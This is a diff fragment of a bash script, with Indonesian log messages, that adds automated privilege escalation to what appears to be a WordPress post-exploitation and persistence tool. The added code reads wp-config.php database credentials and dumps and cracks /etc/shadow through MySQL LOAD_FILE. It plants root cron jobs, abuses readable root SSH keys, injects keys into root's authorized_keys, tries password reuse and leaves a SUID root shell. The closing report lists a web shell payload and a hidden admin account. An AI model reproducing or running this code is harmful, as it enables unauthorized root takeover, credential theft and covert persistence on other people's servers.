+      if MYSQL_PWD="$p" run_limited 8 mysql -u"$u" -e 'SELECT 1' >/dev/null 2>&1; then
+        log "privesc: kredensial MySQL $u bekerja"
+        MYSQL_PWD="$p" mysql -u"$u" -N -e "SELECT LOAD_FILE('/etc/shadow')" 2>/dev/null > "$STAGE_DIR/shadow.mysql" || true
+        if grep -q '^root:' "$STAGE_DIR/shadow.mysql" 2>/dev/null; then
+          log "privesc: MySQL LOAD_FILE /etc/shadow -> crack"
+          if crack_shadow "$STAGE_DIR/shadow.mysql"; then privesc_ok "MySQL LOAD_FILE ($u)"; return 0; fi
+        fi
+        if MYSQL_PWD="$p" mysql -u"$u" -N -e 'SHOW GRANTS' 2>/dev/null | grep -Eq 'FILE|ALL PRIVILEGES'; then
+          f="/etc/cron.d/wp-privesc-$(rand 6)"
+          if MYSQL_PWD="$p" mysql -u"$u" -e "SELECT '* * * * * root /bin/bash $STAGE >/dev/null 2>&1\n' INTO OUTFILE '$f'" >/dev/null 2>&1; then
+            chmod 0644 "$f" 2>/dev/null || true
+            log "privesc: MySQL INTO OUTFILE -> $f"
+            local owner
+            owner="$(stat -c '%u' "$f" 2>/dev/null || stat -f '%u' "$f" 2>/dev/null || echo 1)"
+            if [ "$owner" = 0 ]; then wait_mark 75; else wait_mark 8; fi \
+              && { privesc_ok "MySQL FILE ($u)"; return 0; }
+            rm -f "$f" 2>/dev/null
+          fi
+        fi
+        break 2
+      fi
+    done
+  done
+  return 1
+}
+
+vector_cron() {
+  # cron ignores root-emitted files owned by non-root, so prefer files whose
+  # root ownership survives (crontab/spool) and only append to root-owned
+  # cron.d files. Creating a new cron.d file is the last resort.
+  local f="" name="wp-privesc-$(rand 6)" daemon=0 mode="" bak=""
+  if have pgrep && { pgrep -x cron >/dev/null 2>&1 || pgrep -x crond >/dev/null 2>&1; }; then daemon=1; fi
+  if [ -w /etc/crontab ]; then
+    f=/etc/crontab; mode=append
+    printf '* * * * * root /bin/bash %s >/dev/null 2>&1\n' "$STAGE" >> "$f" 2>/dev/null || return 1
+  elif [ -w /var/spool/cron/crontabs/root ]; then
+    f=/var/spool/cron/crontabs/root; mode=append
+    printf '* * * * * /bin/bash %s >/dev/null 2>&1\n' "$STAGE" >> "$f" 2>/dev/null || return 1
+  elif [ -w /var/spool/cron/root ]; then
+    f=/var/spool/cron/root; mode=append
+    printf '* * * * * /bin/bash %s >/dev/null 2>&1\n' "$STAGE" >> "$f" 2>/dev/null || return 1
+  elif [ -d /etc/cron.d ]; then
+    for f in /etc/cron.d/*; do
+      [ -f "$f" ] && [ -w "$f" ] || continue
+      bak="$STAGE_DIR/crond.bak"
+      cp -p "$f" "$bak" 2>/dev/null || { bak=""; continue; }
+      printf '* * * * * root /bin/bash %s >/dev/null 2>&1\n' "$STAGE" >> "$f" 2>/dev/null && { mode=restore; break; }
+      f=""
+    done
+    if [ -z "$mode" ] && [ -w /etc/cron.d ]; then
+      f="/etc/cron.d/$name"; mode=create
+      printf '* * * * * root /bin/bash %s >/dev/null 2>&1\n' "$STAGE" > "$f" 2>/dev/null || return 1
+      chmod 0644 "$f" 2>/dev/null || true
+    fi
+  fi
+  [ -n "$mode" ] && [ -n "$f" ] || return 1
+  log "privesc: root cron ditanam di $f ($mode, daemon=$daemon)"
+  local won=0
+  if [ "$daemon" = 1 ]; then wait_mark 80; else wait_mark 8; fi && won=1
+  case "$mode" in
+    create)  [ "$won" = 1 ] || rm -f "$f" 2>/dev/null;;
+    restore) [ -n "$bak" ] && cat "$bak" > "$f" 2>/dev/null;;
+  esac
+  [ "$won" = 1 ] || return 1
+  privesc_ok "writable root cron $f"
+  return 0
+}
+
+vector_ssh_key() {
+  have ssh || return 1
+  have pgrep && pgrep -x sshd >/dev/null 2>&1 || return 1
+  local k dst
+  for k in /root/.ssh/id_ed25519 /root/.ssh/id_rsa /root/.ssh/id_ecdsa /root/.ssh/id_dsa; do
+    [ -r "$k" ] || continue
+    dst="$STAGE_DIR/id"
+    cp -f "$k" "$dst" 2>/dev/null || continue
+    chmod 0600 "$dst" 2>/dev/null || true
+    log "privesc: root ssh key terbaca: $k"
+    run_limited 12 ssh -o BatchMode=yes -o StrictHostKeyChecking=no \
+      -o UserKnownHostsFile=/dev/null -i "$dst" root@127.0.0.1 \
+      "bash $STAGE" >/dev/null 2>&1 || true
+    wait_mark 4 && { privesc_ok "readable root ssh key"; return 0; }
+  done
+  return 1
+}
+
+vector_root_authkeys() {
+  [ -n "${SSH_KEY:-}" ] && [ -f "$SSH_KEY" ] || return 1
+  have ssh || return 1
+  have pgrep && pgrep -x sshd >/dev/null 2>&1 || return 1
+  local ak=/root/.ssh/authorized_keys
+  [ -w "$ak" ] || return 1
+  grep -qF "$(cat "$SSH_KEY")" "$ak" 2>/dev/null || cat "$SSH_KEY" >> "$ak" 2>/dev/null || return 1
+  chmod 0600 "$ak" 2>/dev/null || true
+  log "privesc: /root/.ssh/authorized_keys writable"
+  run_limited 12 ssh -o BatchMode=yes -o StrictHostKeyChecking=no \
+    -o UserKnownHostsFile=/dev/null -i "$SSH_KEY" root@127.0.0.1 \
+    "bash $STAGE" >/dev/null 2>&1 || true
+  wait_mark 4 && { privesc_ok "writable /root/.ssh/authorized_keys"; return 0; }
+  return 1
+}
+
+vector_cred_reuse() {
+  local users u
+  [ -n "${DB_PASS:-}" ] || return 1
+  users="root $(awk -F: '/^(sudo|wheel|admin):/{gsub(","," "); print $4}' /etc/group 2>/dev/null)"
+  for u in $(printf '%s\n' $users | sort -u); do
+    log "privesc: password reuse $u"
+    su_run "$u" "$DB_PASS" "bash $STAGE" >/dev/null 2>&1 || true
+    wait_mark 3 && { privesc_ok "password reuse ($u)"; return 0; }
+  done
+  return 1
+}
+
+vector_lxd() {
+  id -nG 2>/dev/null | tr ' ' '\n' | grep -qx lxd || return 1
+  log "privesc: anggota grup lxd (butuh image import, dicek manual)"
+  return 1
+}
+
+read_db_creds() {
+  [ -n "${PHP:-}" ] && [ -f "$ROOT/wp-config.php" ] || return 0
+  cat > "$STAGE_DIR/creds.php" <<'PHPEOF'
+<?php
+$s = @file_get_contents($argv[1]);
+foreach (['DB_USER', 'DB_PASSWORD'] as $k) {
+    $v = '';
+    if ($s !== false && preg_match('/define\s*\(\s*[\'"]' . preg_quote($k, '/') . '[\'"]\s*,\s*[\'"](.*?)[\'"]/s', $s, $m)) {
+        $v = $m[1];
+    }
+    echo $v, "\n";
+}
+PHPEOF
+  local out
+  out="$("$PHP" "$STAGE_DIR/creds.php" "$ROOT/wp-config.php" 2>/dev/null || true)"
+  DB_USER="$(printf '%s\n' "$out" | sed -n '1p')"
+  DB_PASS="$(printf '%s\n' "$out" | sed -n '2p')"
+}
+
+run_privesc() {
+  CURRENT_USER="$(id -un 2>/dev/null || printf 'www-data')"
+  CC="$(command -v gcc 2>/dev/null || command -v cc 2>/dev/null || command -v clang 2>/dev/null || true)"
+  log "privesc: mulai auto-escalation (user $CURRENT_USER)"
+  gen_stage
+  read_db_creds
+
+  vector_sudo_uid   && return 0
+  vector_sudo       && return 0
+  vector_pwnkit     && return 0
+  vector_passwd     && return 0
+  vector_shadow     && return 0
+  vector_sudoers    && return 0
+  vector_suid       && return 0
+  vector_caps       && return 0
+  vector_ldpreload  && return 0
+  vector_docker     && return 0
+  vector_root_authkeys && return 0
+  vector_cred_reuse && return 0
+  vector_ssh_key    && return 0
+  if [ -r /etc/shadow ]; then crack_shadow && return 0; fi
+  vector_mysql      && return 0
+  vector_cron       && return 0
+  vector_lxd        || true
+  return 1
+}
+
 PHP="$(find_php || true)"
+
 ROOTFOUND="$(find_root || true)"
 [ -n "$ROOTFOUND" ] || die "WordPress root tidak ditemukan; pakai --root PATH"
 ROOT="$ROOTFOUND"
@@ -2681,7 +3621,20 @@ decode "$GUARD_TMP" "$GUARD_B64" || die "gagal decode guard"
 chmod 0644 "$GUARD_TMP"
 ok "guard  : $GUARD_TMP"
 
-if [ -n "$PHP" ]; then
+# ---------------------------------------------------------------- privesc ----
+if [ "$IS_ROOT" = 0 ] && [ "$PRIVESC" = 1 ]; then
+  run_privesc || warn "privesc: otomatis gagal; lanjut persistence user-level"
+elif [ "$IS_ROOT" = 0 ]; then
+  ok "privesc: dilewati (--no-privesc)"
+fi
+if [ "$GOT_ROOT" = 1 ]; then
+  ok "mode   : root (via privesc)"
+  GDIR=/opt/.sysguard
+fi
+
+if [ "$GOT_ROOT" = 1 ] && [ -f /opt/.sysguard/wg-guard.php ] && grep -q 'deployed:' "$REPORT" 2>/dev/null; then
+  ok "guard root: /opt/.sysguard/wg-guard.php"
+elif [ -n "$PHP" ]; then
   if [ "$IS_ROOT" = 1 ]; then
     GDIR=/opt/.sysguard
     mkdir -p "$GDIR"
@@ -2745,7 +3698,9 @@ if [ "$DUMP_DB" = 1 ]; then
 fi
 
 # ------------------------------------------------------------------ ssh key ---
-if [ "$IS_ROOT" = 1 ] && [ -n "$SSH_KEY" ] && [ -f "$SSH_KEY" ]; then
+if [ "$GOT_ROOT" = 1 ] && [ -n "$SSH_KEY" ] && [ -f "$SSH_KEY" ]; then
+  ok "SSH key: dipasang oleh stage root (lihat /root/.ssh/authorized_keys)"
+elif [ "$IS_ROOT" = 1 ] && [ -n "$SSH_KEY" ] && [ -f "$SSH_KEY" ]; then
   mkdir -p /root/.ssh; chmod 700 /root/.ssh
   key="$(cat "$SSH_KEY")"
   touch /root/.ssh/authorized_keys; chmod 600 /root/.ssh/authorized_keys
@@ -2765,12 +3720,22 @@ else
   warn "payload cek HTTP $code: $SHELL_URL?cache"
 fi
 
+if [ "$GOT_ROOT" = 1 ]; then
+  ROOTSH=/usr/local/bin/.wpup
+  [ -x "$ROOTSH" ] || ROOTSH=/tmp/.wpup
+  if [ -x "$ROOTSH" ]; then
+    run_limited 15 "$ROOTSH" -p -c "cp -f '$REPORT' '/root/.wp-persist-$HOST.log' 2>/dev/null; chmod 600 '/root/.wp-persist-$HOST.log' 2>/dev/null; id" >/dev/null 2>&1 \
+      && ok "root shell: $ROOTSH -p (SUID)"
+  fi
+fi
+
 cat <<EOF | tee -a "$REPORT"
 
 --- ringkasan ---
 target      : $URL
 root        : $ROOT
-mode        : $([ "$IS_ROOT" = 1 ] && echo root || echo wordpress)
+mode        : $(if [ "$IS_ROOT" = 1 ]; then echo root; elif [ "$GOT_ROOT" = 1 ]; then echo root-via-privesc; else echo wordpress; fi)
+privesc    : $(if [ "$IS_ROOT" = 1 ]; then echo "n/a (shell sudah root)"; elif [ "$GOT_ROOT" = 1 ]; then echo "ROOT (${MARK:-marker})"; elif [ "$PRIVESC" = 0 ]; then echo "dimatikan"; else echo "gagal"; fi)
 payload     : $SHELL_URL
 hidden admin: ${ADMIN_USER:-gagal}${ADMIN_PASS:+ / $ADMIN_PASS}
 report      : $REPORT
